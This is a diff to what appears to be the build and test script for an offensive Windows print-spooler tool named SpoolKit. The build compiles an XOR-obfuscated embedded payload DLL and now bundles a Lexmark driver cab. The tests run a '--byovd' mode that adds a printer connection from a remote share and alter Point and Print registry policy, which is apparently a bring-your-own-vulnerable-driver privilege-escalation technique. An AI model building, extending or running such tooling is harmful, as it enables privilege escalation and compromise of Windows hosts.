@@ -43,7 +43,9 @@ def build():
         f.write("\n    };\n")
         f.write(f"    const byte Key = 0x{key:02X};\n")
         f.write("    public static byte[] Dll\n    {\n        get\n        {\n            var r = new byte[Enc.Length];\n            for (int i = 0; i < Enc.Length; i++) r[i] = (byte)(Enc[i] ^ Key);\n            return r;\n        }\n    }\n}\n")
-    subprocess.run(['mcs', '-out:SpoolKit.exe', '-r:System.ServiceProcess.dll', 'SpoolKit.cs', 'Payload.cs'], check=True)
+    subprocess.run(['mcs', '-out:SpoolKit.exe', '-r:System.ServiceProcess.dll',
+                    '-resource:drivers/LMUD1o40.cab,LexmarkCab.cab',
+                    'SpoolKit.cs', 'Payload.cs', 'Drivers.cs'], check=True)
     print(f"built SpoolKit.exe ({os.path.getsize('SpoolKit.exe')} bytes, payload {len(data)} XOR 0x{key:02X})")
 
 
@@ -214,6 +216,10 @@ reg add "HKLM\Software\Policies\Microsoft\Windows NT\Printers\PackagePointAndPri
     out, err, code = sk('C:\\SpoolKit.exe --byovd "\\\\192.168.122.99\\ACIDDAMAGE"')
     check('--byovd no crash (graceful)', code in (0, 1), f'exit={code}')
     check('--byovd attempts AddPrinterConnection', 'AddPrinterConnection' in out or 'adding remote printer' in out, '')
+
+    # ---- --install-driver flag parsing (unknown name -> graceful) ----
+    out, err, code = sk('C:\\SpoolKit.exe --install-driver bogus')
+    check('--install-driver unknown name', 'unknown embedded driver' in out, '')
 
     # ---- restore + final cleanup ----
     run(RESTORE + CLEAN_FILES)
